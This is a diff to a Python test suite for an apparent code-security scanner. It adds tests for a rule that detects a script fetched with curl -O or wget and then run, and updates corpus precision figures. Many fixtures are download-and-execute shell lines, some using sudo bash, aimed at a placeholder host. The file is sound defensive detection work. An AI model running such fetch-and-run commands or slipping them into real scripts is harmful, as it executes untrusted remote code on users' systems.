@@ -579,6 +579,7 @@ class Suite(unittest.TestCase):
             b"curl -o setup.sh https://example.invalid/setup.sh\nsudo /bin/bash setup.sh\n",
             b"curl -o setup.sh https://example.invalid/setup.sh\nchmod +x setup.sh\n./setup.sh\n",
             b"curl -o ./setup.sh https://example.invalid/setup.sh\nsh setup.sh\n",
+            b"curl -o setup.sh https://example.invalid/setup.sh\n./setup.sh\n",
         ):
             findings = bg.inspect_source(raw)["findings"]
             self.assertEqual([f["rule_id"] for f in findings], ["code.split_download_and_execute_candidate"])
@@ -649,6 +650,99 @@ class Suite(unittest.TestCase):
         findings = bg.inspect_source(raw + b"sh setup.sh\n")["findings"]
         self.assertEqual([f["rule_id"] for f in findings],
                          ["code.split_download_and_execute_candidate"])
+        self.assertEqual(findings[0]["matches"], 1)
+
+    def test_split_download_and_execute_remote_name_detected(self):
+        # G29: a remote fetch saved under the remote name (curl -O/
+        # --remote-name, or plain wget with no -O) in the same file as a
+        # later execution of that same file — a shell running it, or the
+        # file executed directly, with an optional "chmod +x" step in
+        # between. The local name comes from the URL's last path segment,
+        # with any query or fragment stripped.
+        for raw in (
+            b"curl -O https://example.invalid/setup.sh\nsh setup.sh\n",
+            b"curl --remote-name https://example.invalid/install.sh\nbash install.sh\n",
+            b"wget https://example.invalid/setup.sh\nsh ./setup.sh\n",
+            b"wget -q https://example.invalid/run.sh\nchmod +x run.sh && ./run.sh\n",
+            b"curl -O \"https://example.invalid/setup.sh\"\nsh setup.sh\n",
+            b"curl -O https://example.invalid/setup.sh?x=1\nsh setup.sh\n",
+            b"curl -O https://example.invalid/setup.sh && bash setup.sh\n",
+            b"curl -O https://example.invalid/setup.sh\nsudo /bin/bash setup.sh\n",
+            b"wget https://example.invalid/dir/setup.sh\n./setup.sh\n",
+            b"curl -O https://example.invalid/setup.sh\nchmod +x setup.sh\n./setup.sh\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual([f["rule_id"] for f in findings], ["code.split_download_and_execute_remote_name_candidate"])
+            self.assertEqual(findings[0]["classification"], "candidate_requires_review")
+            self.assertEqual(findings[0]["matches"], 1)
+
+    def test_split_download_and_execute_remote_name_negatives(self):
+        # A download alone, an execution alone, downloading one file
+        # while running another, a URL with no usable local name (host
+        # only, trailing slash, URL-encoded segment), an explicit-output
+        # download (the G25 shape, not this one), curl
+        # --remote-name-all, or a download followed by inspection or
+        # extraction of the file: none of these is a remote-name split
+        # download-and-execute of the same file.
+        for raw in (
+            b"curl -O https://example.invalid/setup.sh\n",
+            b"sh setup.sh\n",
+            b"curl -O https://example.invalid/a.sh\nsh b.sh\n",
+            b"curl -O https://example.invalid/\nsh setup.sh\n",
+            b"curl -O https://example.invalid\nsh setup.sh\n",
+            b"curl -O https://example.invalid/setup%20x.sh\nsh setup.sh\n",
+            b"wget -O b.sh https://example.invalid/a.sh\nsh b.sh\n",
+            b"wget --output-document=b.sh https://example.invalid/a.sh\nsh b.sh\n",
+            b"curl --remote-name-all https://example.invalid/a.sh https://example.invalid/b.sh\nsh a.sh\n",
+            b"curl -O https://example.invalid/setup.sh\ncat setup.sh\n",
+            b"curl -O https://example.invalid/setup.sh\ntar -xzf setup.sh\n",
+            b"curl -O https://example.invalid/setup.sh\nrm setup.sh\n",
+            b"curl -O https://example.invalid/setup.sh\n# run setup.sh later\n",
+            b"wget https://example.invalid/tool.tar.gz\ntar -xzf tool.tar.gz\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertNotIn("code.split_download_and_execute_remote_name_candidate",
+                             [f["rule_id"] for f in findings])
+        # An explicit-output download fires the G25 rule, not this one.
+        findings = bg.inspect_source(
+            b"wget -O b.sh https://example.invalid/a.sh\nsh b.sh\n")["findings"]
+        self.assertEqual([f["rule_id"] for f in findings],
+                         ["code.split_download_and_execute_candidate"])
+
+    def test_split_download_and_execute_remote_name_in_shell_script(self):
+        (self.project / "setup.sh").write_text(
+            "#!/bin/sh\ncurl -O https://example.invalid/setup.sh\nsh setup.sh\n")
+        report = self.scan(["setup.sh"])
+        self.assertTrue(report["complete"])
+        self.assertEqual(report["candidate_findings"], 1)
+        self.assertEqual(report["files"][0]["findings"][0]["rule_id"],
+                         "code.split_download_and_execute_remote_name_candidate")
+
+    def test_split_download_and_execute_remote_name_malformed_not_processed(self):
+        for raw in (b"\xff", b"a\x00b"):
+            with self.assertRaises(bg.BoundaryError):
+                bg.inspect_source(b"curl -O https://example.invalid/setup.sh\nsh setup.sh\n" + raw)
+
+    def test_split_download_and_execute_remote_name_size_cap(self):
+        (self.project / "big.sh").write_bytes(
+            b"curl -O https://example.invalid/setup.sh\nsh setup.sh\n" + b"a" * bg.MAX_FILE_BYTES)
+        self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
+
+    def test_split_download_and_execute_remote_name_many_downloads_stay_fast(self):
+        # The G29 matcher is two-pass like G25's, for the same reason:
+        # a single regex with a lazy cross-line gap would be quadratic
+        # in the number of download lines. A download-heavy file must
+        # still scan quickly.
+        raw = b"curl -O https://example.invalid/x.sh\n" * 2000
+        start = time.monotonic()
+        findings = bg.inspect_source(raw)["findings"]
+        self.assertLess(time.monotonic() - start, 2.0)
+        self.assertEqual(findings, [])
+        # The same shape with one execution at the end still fires once:
+        # every earlier download sits inside the first match span.
+        findings = bg.inspect_source(raw + b"sh x.sh\n")["findings"]
+        self.assertEqual([f["rule_id"] for f in findings],
+                         ["code.split_download_and_execute_remote_name_candidate"])
         self.assertEqual(findings[0]["matches"], 1)
 
     def test_missing_file_error_is_fixed_and_redacted(self):
@@ -1455,15 +1549,17 @@ class Corpus(unittest.TestCase):
                                "code.credential_in_network_data_candidate",
                                "code.credential_in_header_or_url_candidate",
                                "code.split_download_and_execute_candidate",
-                               "code.credential_in_other_header_candidate"):
+                               "code.credential_in_other_header_candidate",
+                               "code.split_download_and_execute_remote_name_candidate"):
                     # Corpus v1 predates the G9 rule, the G13 rule, the
-                    # G16 rule, the G21 rule, the G23 rule, the G25 rule
-                    # and the G27 rule: no fixture exercises any of them,
-                    # so their per-rule rates are undefined here; each is
-                    # defined in its own corpus version — v2 (G10),
-                    # v3 (G14), v4 (G17), v5 (G22), v6 (G24) for the
-                    # G23 rule, v7 (G26) for the G25 rule and v8 (G28)
-                    # for the G27 rule.
+                    # G16 rule, the G21 rule, the G23 rule, the G25 rule,
+                    # the G27 rule and the G29 rule: no fixture exercises
+                    # any of them, so their per-rule rates are undefined
+                    # here; each is defined in its own corpus version —
+                    # v2 (G10), v3 (G14), v4 (G17), v5 (G22), v6 (G24)
+                    # for the G23 rule, v7 (G26) for the G25 rule,
+                    # v8 (G28) for the G27 rule and v9 (G30) for the
+                    # G29 rule.
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -1504,8 +1600,9 @@ class Corpus(unittest.TestCase):
         # null in v1); the G13 rule's rates stay null here until corpus
         # v3 (G14), the G16 rule's rates stay null until corpus v4 (G17),
         # the G21 rule's rates stay null until corpus v5 (G22), the G23
-        # rule's rates are defined in corpus v6 (G24) and the G27 rule's
-        # rates are defined in corpus v8 (G28). The G25 rule
+        # rule's rates are defined in corpus v6 (G24), the G27 rule's
+        # rates are defined in corpus v8 (G28) and the G29 rule's rates
+        # are defined in corpus v9 (G30). The G25 rule
         # has no fixture in v2 — its single firing is the n11 mismatch
         # above (FP 1, precision 0.0, recall undefined).
         for rule_id, metrics in result["per_rule"].items():
@@ -1514,7 +1611,8 @@ class Corpus(unittest.TestCase):
                                "code.encoded_payload_to_shell_candidate",
                                "code.credential_in_network_data_candidate",
                                "code.credential_in_header_or_url_candidate",
-                               "code.credential_in_other_header_candidate"):
+                               "code.credential_in_other_header_candidate",
+                               "code.split_download_and_execute_remote_name_candidate"):
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -1587,7 +1685,8 @@ class Corpus(unittest.TestCase):
                 if rule_id in ("code.encoded_payload_to_shell_candidate",
                                "code.credential_in_network_data_candidate",
                                "code.credential_in_header_or_url_candidate",
-                               "code.credential_in_other_header_candidate"):
+                               "code.credential_in_other_header_candidate",
+                               "code.split_download_and_execute_remote_name_candidate"):
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -1648,7 +1747,8 @@ class Corpus(unittest.TestCase):
             with self.subTest(rule=rule_id):
                 if rule_id in ("code.credential_in_network_data_candidate",
                                "code.credential_in_header_or_url_candidate",
-                               "code.credential_in_other_header_candidate"):
+                               "code.credential_in_other_header_candidate",
+                               "code.split_download_and_execute_remote_name_candidate"):
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -1743,6 +1843,13 @@ class Corpus(unittest.TestCase):
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
+                if rule_id == "code.split_download_and_execute_remote_name_candidate":
+                    # No fixture exercises the G29 rule in v5, so its
+                    # per-rule rates are undefined here; they are defined
+                    # in corpus v9 (G30).
+                    self.assertIsNone(metrics["precision"])
+                    self.assertIsNone(metrics["recall"])
+                    continue
                 self.assertEqual(metrics["precision"], 1.0)
                 self.assertEqual(metrics["recall"], 1.0)
         credential = result["per_rule"]["code.credential_in_network_data_candidate"]
@@ -1822,6 +1929,13 @@ class Corpus(unittest.TestCase):
                     self.assertEqual(metrics["precision"], 0.0)
                     self.assertIsNone(metrics["recall"])
                     continue
+                if rule_id == "code.split_download_and_execute_remote_name_candidate":
+                    # No fixture exercises the G29 rule in v6, so its
+                    # per-rule rates are undefined here; they are defined
+                    # in corpus v9 (G30).
+                    self.assertIsNone(metrics["precision"])
+                    self.assertIsNone(metrics["recall"])
+                    continue
                 self.assertEqual(metrics["precision"], 1.0)
                 self.assertEqual(metrics["recall"], 1.0)
         header = result["per_rule"]["code.credential_in_header_or_url_candidate"]
@@ -1855,21 +1969,28 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
         self.assertEqual(result["corpus_version"], "7")
         self.assertEqual(result["entries_evaluated"], 77)
-        # v7's labels predate G27, and one of them is the scope limit
-        # G27 closes: n29 documents a token under an X-Api-Key header as
-        # a negative for the G23 Authorization/Cookie-only rule, so
-        # against the current rule set it is the single expected mismatch
-        # — the frozen manifest is untouched; corpus v8 (G28)
-        # re-measured n29 with revised fixtures.
-        self.assertEqual(len(result["mismatches"]), 1)
+        # v7's labels predate G27 and G29, and two of them are scope
+        # limits those rules close: n29 documents a token under an
+        # X-Api-Key header as a negative for the G23
+        # Authorization/Cookie-only rule, and n35 documents a curl -O
+        # remote-name download-then-run as a negative for the G25
+        # explicit-output rule, so against the current rule set they are
+        # the two expected mismatches — the frozen manifest is untouched;
+        # corpus v8 (G28) re-measured n29 with revised fixtures, and
+        # corpus v9 (G30) re-measures n35 the same way.
+        self.assertEqual(len(result["mismatches"]), 2)
         self.assertEqual(result["mismatches"][0]["id"], "n29-curl-header-x-api-key")
         self.assertEqual(result["mismatches"][0]["expected"], [])
         self.assertEqual(result["mismatches"][0]["actual"],
                          ["code.credential_in_other_header_candidate"])
+        self.assertEqual(result["mismatches"][1]["id"], "n35-curl-remote-name-form")
+        self.assertEqual(result["mismatches"][1]["expected"], [])
+        self.assertEqual(result["mismatches"][1]["actual"],
+                         ["code.split_download_and_execute_remote_name_candidate"])
         self.assertEqual(result["overall"]["true_positives"], 40)
-        self.assertEqual(result["overall"]["false_positives"], 1)
+        self.assertEqual(result["overall"]["false_positives"], 2)
         self.assertEqual(result["overall"]["false_negatives"], 0)
-        self.assertEqual(result["overall"]["precision"], 40 / 41)
+        self.assertEqual(result["overall"]["precision"], 40 / 42)
         self.assertEqual(result["overall"]["recall"], 1.0)
         # Twelve rules have defined per-rule rates here (the G25
         # split-download-and-execute rule's were null in v1, v2, v3, v4,
@@ -1877,10 +1998,20 @@ class Corpus(unittest.TestCase):
         # label (TP 6), the G23 rule fires on p25-p29 plus n25 (TP 6),
         # and the G21 rule fires on p20-p24 plus n30 (TP 6). The G27
         # rule has no fixture in v7 — its single firing is the n29
-        # mismatch above (FP 1, precision 0.0, recall undefined).
+        # mismatch above (FP 1, precision 0.0, recall undefined) — and
+        # the G29 rule has no fixture in v7 either — its single firing
+        # is the n35 mismatch above (FP 1, precision 0.0, recall
+        # undefined).
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
                 if rule_id == "code.credential_in_other_header_candidate":
+                    self.assertEqual(metrics["true_positives"], 0)
+                    self.assertEqual(metrics["false_positives"], 1)
+                    self.assertEqual(metrics["false_negatives"], 0)
+                    self.assertEqual(metrics["precision"], 0.0)
+                    self.assertIsNone(metrics["recall"])
+                    continue
+                if rule_id == "code.split_download_and_execute_remote_name_candidate":
                     self.assertEqual(metrics["true_positives"], 0)
                     self.assertEqual(metrics["false_positives"], 1)
                     self.assertEqual(metrics["false_negatives"], 0)
@@ -1924,21 +2055,41 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
         self.assertEqual(result["corpus_version"], "8")
         self.assertEqual(result["entries_evaluated"], 87)
-        self.assertEqual(result["mismatches"], [])
+        # v8's labels predate G29, and one of them is the scope limit
+        # G29 closes: n35 documents a curl -O remote-name download-then-
+        # run as a negative for the G25 explicit-output rule, so against
+        # the current rule set it is the single expected mismatch — the
+        # frozen manifest is untouched; corpus v9 (G30) re-measures n35
+        # with revised fixtures.
+        self.assertEqual(len(result["mismatches"]), 1)
+        self.assertEqual(result["mismatches"][0]["id"], "n35-curl-remote-name-form")
+        self.assertEqual(result["mismatches"][0]["expected"], [])
+        self.assertEqual(result["mismatches"][0]["actual"],
+                         ["code.split_download_and_execute_remote_name_candidate"])
         self.assertEqual(result["overall"]["true_positives"], 49)
-        self.assertEqual(result["overall"]["false_positives"], 0)
+        self.assertEqual(result["overall"]["false_positives"], 1)
         self.assertEqual(result["overall"]["false_negatives"], 0)
-        self.assertEqual(result["overall"]["precision"], 1.0)
+        self.assertEqual(result["overall"]["precision"], 49 / 50)
         self.assertEqual(result["overall"]["recall"], 1.0)
-        # All thirteen rules have defined per-rule rates here (the G27
+        # Thirteen rules have defined per-rule rates here (the G27
         # credential-in-other-header rule's were null in v1, v2, v3, v4,
         # v5, v6 and v7); the G27 rule fires on p35-p39 plus the revised
         # n29 label (TP 6), the G23 rule fires on p25-p29 plus n25 and
         # n39 (TP 7), the G21 rule fires on p20-p24 plus n30 and n41
         # (TP 7), and the private-key rule fires on p01, p24 and p39
         # (TP 3). The G25 rule still fires on p30-p34 plus n11 (TP 6).
+        # The G29 rule has no fixture in v8 — its single firing is the
+        # n35 mismatch above (FP 1, precision 0.0, recall undefined);
+        # its per-rule rates are defined in corpus v9 (G30).
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
+                if rule_id == "code.split_download_and_execute_remote_name_candidate":
+                    self.assertEqual(metrics["true_positives"], 0)
+                    self.assertEqual(metrics["false_positives"], 1)
+                    self.assertEqual(metrics["false_negatives"], 0)
+                    self.assertEqual(metrics["precision"], 0.0)
+                    self.assertIsNone(metrics["recall"])
+                    continue
                 self.assertEqual(metrics["precision"], 1.0)
                 self.assertEqual(metrics["recall"], 1.0)
         other = result["per_rule"]["code.credential_in_other_header_candidate"]
